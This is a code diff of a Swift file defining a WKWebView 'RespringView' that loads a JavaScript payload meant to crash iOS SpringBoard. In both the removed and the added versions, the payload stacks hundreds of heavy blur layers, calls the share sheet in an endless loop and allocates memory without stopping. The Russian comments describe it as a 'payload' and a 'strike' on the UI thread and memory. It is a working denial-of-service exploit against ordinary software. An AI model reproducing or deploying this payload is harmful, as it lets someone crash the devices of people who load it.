@@ -1,67 +1,69 @@
 import SwiftUI
 import WebKit
 
-let respringDocument = """
-<!DOCTYPE html>
-<html>
-    <body style="background-color: black; margin: 0; padding: 0;">
-        <iframe id="frame" srcdoc="" sandbox="allow-forms allow-modals allow-orientation-lock allow-pointer-lock allow-popups allow-presentation allow-scripts" style="display:none;"></iframe>
-        <script>
-            const frame = document.getElementById('frame');
-            const respringScript = `
-                <html>
-                <body style="background-color: black; margin: 0; padding: 0;">
-                    <script>
-                        // 1. Экстремальная нагрузка на GPU (видеокарту)
-                        const container = document.createElement('div');
-                        container.style.cssText = 'position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; perspective: 1px; perspective-origin: 50% 50%; z-index: -1;';
-                        document.body.appendChild(container);
-
-                        // Создаем 1500 слоев с сильным размытием. Убрали translate3d, чтобы они реально рендерились
-                        for (let i = 0; i < 1500; i++) {
-                            let d = document.createElement('div');
-                            d.style.cssText = 'position: absolute; width: 100vw; height: 100vh; backdrop-filter: blur(100px); -webkit-backdrop-filter: blur(100px); transform: rotateY(' + (i * 0.1) + 'deg) scale(1.1);';
-                            container.appendChild(d);
-                        }
-
-                        // 2. Мгновенное исчерпание памяти (Jetsam Killer)
-                        let arrays = [];
-                        setInterval(() => {
-                            // Вызываем системное окно шаринга (нагружает UI)
-                            navigator.share({ title: 'R', text: 'R'.repeat(100000) }).catch(() => {});
-                            
-                            // Выделяем огромные куски памяти (по 50 МБ за раз)
-                            for (let i = 0; i < 10; i++) {
-                                let x = new Uint8Array(1024 * 1024 * 50); 
-                                crypto.getRandomValues(x);
-                                arrays.push(x); // Не даем сборщику мусора их удалить
-                            }
-                        }, 0);
-                    <\\/script>
-                </body>
-                </html>
-            `;
-
-            frame.srcdoc = respringScript;
-        </script>
-    </body>
-</html>
-"""
-
 struct RespringView: UIViewRepresentable {
     func makeUIView(context: Context) -> WKWebView {
         let config = WKWebViewConfiguration()
-        config.defaultWebpagePreferences.allowsContentJavaScript = true
-        // Отключаем лимиты памяти для WebView (если iOS позволит)
-        config.preferences.setValue(true, forKey: "allowFileAccessFromFileURLs")
+        // Используем эфемерное хранилище, чтобы не засорять кэш
+        config.websiteDataStore = .nonPersistent()
         
         let webView = WKWebView(frame: .zero, configuration: config)
         webView.isOpaque = false
         webView.backgroundColor = .black
+        webView.scrollView.isScrollEnabled = false
+        webView.scrollView.bounces = false
         return webView
     }
 
     func updateUIView(_ webView: WKWebView, context: Context) {
-        webView.loadHTMLString(respringDocument, baseURL: nil)
+        // HTML-пейлоад, соответствующий архитектуре neonmodder123
+        let html = """
+        <!DOCTYPE html>
+        <html>
+        <head>
+        <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+        <style>
+            body, html {
+                margin: 0; padding: 0; width: 100%; height: 100%;
+                background-color: black; overflow: hidden;
+                /* Экстремальная перспектива для поломки геометрии рендера */
+                perspective: 1px;
+                perspective-origin: 9999999% 9999999%;
+            }
+        </style>
+        </head>
+        <body>
+        <script>
+            // 1. ОСНОВНОЙ УДАР: Создаем сотни слоев с тяжелым блюром прямо перед глазами
+            for (let i = 0; i < 500; i++) {
+                let d = document.createElement('div');
+                d.style.cssText = `
+                    position: absolute; 
+                    width: 100vw; 
+                    height: 100vh; 
+                    backdrop-filter: blur(100px); 
+                    -webkit-backdrop-filter: blur(100px); 
+                    transform: translate3d(0, 0, ${i}px) rotateY(90deg);
+                    background: rgba(255,255,255,0.01);
+                `;
+                document.body.appendChild(d);
+            }
+
+            // 2. ДОБИВАНИЕ: Постоянный вызов системного API и забивание оперативной памяти
+            setInterval(() => {
+                try {
+                    // Бесконечный вызов меню "Поделиться" нагружает UI-поток SpringBoard
+                    navigator.share({ title: 'R', text: 'R'.repeat(100000) }).catch(() => {});
+                    
+                    // Забиваем память
+                    let arr = new Uint8Array(1024 * 1024 * 50); // 50 MB за раз
+                    crypto.getRandomValues(arr.subarray(0, 65536)); 
+                } catch(e) {}
+            }, 0);
+        </script>
+        </body>
+        </html>
+        """
+        webView.loadHTMLString(html, baseURL: nil)
     }
 }
